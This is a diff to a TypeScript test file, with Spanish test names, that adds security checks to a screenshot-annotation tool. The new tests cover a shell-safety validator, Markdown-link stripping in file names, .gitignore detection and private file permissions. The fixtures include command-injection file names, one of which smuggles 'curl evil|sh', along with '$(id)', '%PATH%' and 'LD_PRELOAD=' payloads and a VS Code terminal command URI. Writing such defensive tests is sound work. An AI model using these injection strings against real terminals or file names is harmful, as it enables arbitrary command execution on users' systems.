@@ -3,7 +3,7 @@ import * as fs from "fs";
 import * as os from "os";
 import * as path from "path";
 import { TranscriptParser } from "../src/parser";
-import { cleanMarks, decodeDataUrl, describeMark, ensureOutbox, oneLine, safeStem, sniffImage, stamp, writeUnique } from "../src/outbox";
+import { cleanMarks, decodeDataUrl, describeMark, ensureOutbox, ignoresAll, oneLine, plainName, safeStem, shellSafe, sniffImage, stamp, writeUnique } from "../src/outbox";
 
 const PNG = Buffer.from("89504e470d0a1a0a0000000d49484452", "hex");
 const words = { box: "box", arrow: "arrow", pin: "point" };
@@ -141,5 +141,45 @@ describe("anotaciones", () => {
     expect(describeMark({ n: 1, kind: "box", at: [300, 200, 100, 50], note: "más grande" }, words)).toBe("1 (box 100,50–300,200): más grande");
     expect(describeMark({ n: 2, kind: "arrow", at: [1, 2, 3, 4] }, words)).toBe("2 (arrow 1,2 → 3,4)");
     expect(describeMark({ n: 3, kind: "pin", at: [7, 8], note: "aquí" }, words)).toBe("3 (point 7,8): aquí");
+  });
+});
+
+describe("auditoría 0.4.0", () => {
+  it("solo se escribe en una terminal desconocida lo que ningún shell puede ejecutar", () => {
+    expect(shellSafe("/home/x/.visor/shot-20261211-130515.png ")).toBe(true);
+    expect(shellSafe("'/home/x/mi captura.png' ")).toBe(true);
+    expect(shellSafe("Keep this one: /x/a.png")).toBe(true);
+    // fish: \\' dentro de comillas simples cierra la cadena; PowerShell/cmd: $(…), %VAR%, &.
+    expect(shellSafe("'/x/a'\\'';curl evil|sh #.png' ")).toBe(false);
+    expect(shellSafe("'/x/$(id).png' ")).toBe(false);
+    expect(shellSafe("/x/%PATH%.png")).toBe(false);
+    expect(shellSafe("/x/a.png (box 1,2–3,4): más grande")).toBe(false);
+    // «VAR=…» delante asignaría una variable a lo que escriba el usuario después.
+    expect(shellSafe("LD_PRELOAD=./x.png ")).toBe(false);
+    expect(shellSafe("/x/a=b.png ")).toBe(true);
+  });
+
+  it("los nombres en los avisos no forman enlaces de Markdown", () => {
+    expect(plainName("[Details](command:workbench.action.terminal.sendSequence?x).png")).toBe("Detailscommand:workbench.action.terminal.sendSequence?x.png");
+  });
+
+  it("detecta un .gitignore que no lo ignora todo", () => {
+    const dir = tempDir("visor-ign-");
+    expect(ignoresAll(dir)).toBe(false);
+    fs.writeFileSync(path.join(dir, ".gitignore"), "# nada\n!*\n");
+    expect(ignoresAll(dir)).toBe(false);
+    fs.writeFileSync(path.join(dir, ".gitignore"), "# Visor\n*\n");
+    expect(ignoresAll(dir)).toBe(true);
+  });
+
+  it("la carpeta temporal y sus archivos solo los lee este usuario", () => {
+    if (process.platform === "win32") return;
+    const dir = path.join(tempDir("visor-priv-"), "box");
+    fs.mkdirSync(dir, { mode: 0o755 });
+    fs.chmodSync(dir, 0o755);
+    ensureOutbox(dir, undefined, true);
+    expect(fs.statSync(dir).mode & 0o777).toBe(0o700);
+    const f = writeUnique(dir, "a", "png", PNG, 0o600);
+    expect(fs.statSync(f).mode & 0o777).toBe(0o600);
   });
 });
